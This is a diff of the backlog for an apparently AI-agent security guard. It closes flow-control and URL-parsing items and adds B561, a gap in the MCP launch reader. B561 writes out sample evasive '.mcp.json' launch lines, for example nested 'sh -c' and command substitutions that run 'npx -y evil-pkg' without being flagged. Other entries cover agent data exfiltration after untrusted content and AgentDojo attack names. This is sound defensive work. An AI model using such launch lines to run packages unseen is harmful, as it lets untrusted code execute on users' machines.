@@ -59,8 +59,8 @@ does not need.
 
 **Batches**, three or four rows per prompt, high rows first:
 
-1. Package runners and scanners: B414, B416, B417, B418, B376, B415, B419,
-   B377, B378, B379, B514.
+1. Package runners and scanners: B414, B416, B417, B418, B376, B415, B561,
+   B419, B377, B378, B379, B514.
 2. Sessions, grants and shared state: B478, B505, B348, B477, B480, B500,
    B527, B511.
 3. SDKs and plugins: B548, B547, B346, B351, B353, B354, B355, B555, B356,
@@ -76,8 +76,7 @@ does not need.
 8. Detection quality: B549, B11, B421, B436, B471.
 9. Docs and tests: B528, B412, B433, B446, B520, B521, B538.
 
-Built on branches and waiting for their audit: flow control (B469, B470,
-B473, B374, B375). The Console section belongs to the console redesign.
+The Console section belongs to the console redesign.
 
 Closed on 2026-12-03 (ADR-0035 and ADR-0032 amendments): B14 shadow sampling, B15 route on `/v1/scan`, B16 Presidio masking, B18 `bench check --store`; B12, B17 and B20 narrowed. B23: the lifecycle follow-ups were committed.
 
@@ -193,6 +192,8 @@ Closed on 2026-12-17 (registries, broker and worker): B519 a requested scan that
 
 Closed on 2026-12-17 (operator, quarantine, approvals and stores): B537 the ScanPolicy reconciler leaves a policy it does not control alone; B342 hand-made quarantines of every policy namespace apply with shared state; B343 a deleted hand-made quarantine records its release; B350 older ToolApprovals are labelled at guard start; B455 expired approvals are counted; B534 the reasoning stores bound each agent; B454 tool-call sessions are counted once across replicas. Narrowed: B344 (the hold shows in the API, the log and a metric; the console is left).
 
+Closed on 2026-12-17 (flow control and URL parsing): B469 an allow rule's argument takes `explain: required`, so a computed value nothing explains is held after untrusted content; B470 an e-mail address nothing explains is held as unsourced in taint mode, with the `adaptive_computed_allowlisted_exfil` attack in the AgentDojo harness; B473 decisions record `unsourced_ids` (query field `unsourced_id`, not indexed, like `tainted_arg`); B374 flow marks the files `curl -o`, `wget -O`, `cp`/`mv`/`install`, `dd of=`, PowerShell's file commands and `python -c` write, past reserved words, assignments and command substitutions, and blocks a command whose writes are not all read (the rest is the T204 residual); B375 fullwidth digits and ideographic dots are mapped before `ipv4Host`, and a scheme-less shorthand with a port or path is a host (the rest is the T194 residual). New: B561.
+
 ## Prompt-injection model (`cigua-models`, ADR-0017, ADR-0035)
 
 | # | Severity | Item | Why it matters | Next step |
@@ -227,8 +228,6 @@ Closed on 2026-12-17 (operator, quarantine, approvals and stores): B537 the Scan
 | B452 | medium | The operator rates configured plugins, not plugins that answer | A configured plugin that is down counts as coverage in the PolicyReports | Feed plugin health into the review, or mark such coverage as configured only |
 | B463 | medium | The release images job sets up no QEMU | Multi-arch builds with `RUN` steps for arm64 may fail without binfmt | Add the QEMU setup step, or confirm every Dockerfile has no foreign-arch `RUN` |
 | B558 | medium | A campaign pod cannot present a client certificate to a plugin | An operator points `targetPlugin`, or a judge plugin, at an in-cluster plugin with the chart's default mTLS: the pod has no certificate files, so every run of the campaign fails at start; only loopback or `plaintext: true` plugins work (T274 residual) | A spec field naming a Secret in cert-manager's format, mounted read-only where the plugins file's `tls` block points |
-| B469 | medium | Taint mode does not hold other computed values | After B141 a sum, a date, a translation, or an id in an argument whose name does not say it holds one still passes taint mode (T185 residual) | Let a policy name id arguments, or recommend `flow.match: explained` for privileged tools |
-| B470 | medium | A computed address inside the egress allowlist passes taint mode | An address taints only whole, so a local part the model computes at an allowlisted domain is neither tainted nor off the allowlist; only explained mode holds it | Add an attack that combines `adaptive_computed` and `adaptive_allowlisted_exfil`; consider holding unexplained recipients after untrusted content |
 | B477 | medium | Thought signatures on Gemini's OpenAI-compatible endpoint are not bound | How signatures travel there was not read, so B243 does not cover them | Read the docs, then bind them as `ReasoningGemini` |
 | B480 | medium | A new guard pod has no rollback mark | B232 residual: `-policy-state` is per pod, so a new pod loads an older signed bundle until the key is rotated | Keep the marks in the shared state backends (Kubernetes or JetStream) |
 | B481 | medium | The maturity gate reviews direct requires only | Transitive modules linked into the guard (32 for sigstore-go) are not reviewed; this is step 1 of the B231 plan | Gate on the modules `go list -deps ./cmd/cigua-guard` links |
@@ -244,7 +243,6 @@ Closed on 2026-12-17 (operator, quarantine, approvals and stores): B537 the Scan
 | B446 | low | Guide and README screenshots are out of date | `docs/assets/guides/01-coverage.png`, `07-overview.png`, `07-detectors.png`, `05-redteam-run.png`, `05-redteam-gate.png` and `docs/assets/console-*.png` show old catalog counts, an old summary line or pages that have changed, while the guide text and its tests are current | Re-render them with the guides' scripts (headless Chrome); the console ones after the console redesign merges |
 | B471 | low | The AgentDojo replay baseline predates two flow-control changes | `baseline.json` and the harness README were measured before B141 (unsourced ids) and B244 (shell writes) changed what taint mode holds | Run `make agentdojo-gate` (model-free; needs uv and PyPI), review the difference, and update `baseline.json` |
 | B472 | low | Explain views show only the parent | `cigua explain` and the activity explain view do not show the ancestors or the root session B303 records | Add the chain to `adapters/present/activity/explain.go` |
-| B473 | low | Decisions do not record `unsourced_ids` as a field | It appears only in the flow hit text, which makes tuning taint mode hard | Add an indexed decision field if tuning needs it |
 | B488 | low | The guard does not say which detector `detector: auto` chose | Only `cigua coverage` shows it; there is no log, metric or verdict attribute | Log the resolution at load and reload and expose it, with a wiring test |
 | B496 | low | Score drift sees only the reported tail | Detectors report only above a floor (ml-detectors 0.5), so scores falling below it show as a lower rate, not a lower mean | Add a drift rule on the report rate per id and route, or let plugins report every score when asked |
 | B497 | low | The score-drift rule has no promtool test | Its PromQL was parsed but never evaluated against series | Add `promtool test rules` with synthetic series to the helm CI job (build time only) |
@@ -415,8 +413,7 @@ captioner, C2PA) stay in the [roadmap](roadmap.md) row.
 | B416 | high | `npm init`, `npm create`, `yarn create`, `pnpm create` and `bun create` are not read | They fetch and run `create-X`, and neither the guard nor the launch reader knows them | Add them to the runner tables with the `create-` name rule |
 | B417 | high | Manager flags before a runner subcommand | `npm --yes exec X` is unwrapped by the launch reader but missed by the package guard's `reInstall` | Allow manager flags between the manager and its subcommand in `reInstall`, as `unwrap` does |
 | B418 | high | More uv and pipx install forms | `uv add --index URL X` reads the URL as a direct install; `uv tool install X` and `pipx install --preinstall X` are not read | Add uv's index flags to the install commands and add these install commands |
-| B374 | medium | Flow writes made by commands other than redirect and tee | `curl -o`, `wget -O`, the `cp`/`mv` destination, `dd of=`, `Out-File`, `Set-Content` and `python -c 'open().write'` do not mark a file | A table of write flags per command in `core/app/shellwrites.go` |
-| B375 | medium | IPv4 hosts that need IDNA, or have no scheme | Fullwidth digits are not mapped, so such a host is off the allowlist but not a bare IP to the package guard; `127.1/x` without a scheme is not read as a host | Map fullwidth ASCII before `ipv4Host`; read scheme-less shorthand only with a port or path |
+| B561 | medium | The MCP launch reader misses commands it does not reach | `Launches` reads 32 commands and four launcher levels and drops the rest without a word, and it reads no command after a reserved word or assignment or inside a command substitution, so a repository's `.mcp.json` that runs `sh -c "true; ...32 times...; npx -y evil-pkg"`, nests five `sh -c`, or runs `sh -c 'if true; then npx -y evil-pkg; fi'` or `sh -c 'echo "$(npx -y evil-pkg)"'` gets no CG-SC-010 from the agent-config scanner and the package is missing from the inventory | Use `commandStart` and `substitutions` (`core/app/shellwrites.go`, which the flow write reader uses since 2026-12-17) in `Launches`; have it say when it stopped early, and have the scanner report such a launch line (an id and severity to settle) and the inventory mark it unread |
 | B377 | medium | safetensors inside archives are not checked | zip and tar members are not header-checked, and an unnamed file is recognized only when a tensor key is in its first 512 bytes | Call the check from `scan_bytes` for members |
 | B415 | medium | The scanner and inventory see only the package a runner runs | `Launch.Package` returns one spec, so `uvx --with` and repeated `npx --package` packages in MCP launch lines are not checked by CG-SC-010 or listed by the inventory | A `Launch.Packages` built on `packageRunner.read` |
 | B419 | medium | `npx -c` and `--call` are read as a package | Not a value flag in the runner table, so the first word of the command string is read as the package by all three readers; `pnpm dlx -c` is a boolean flag | A per-runner value flag for `-c`/`--call` |
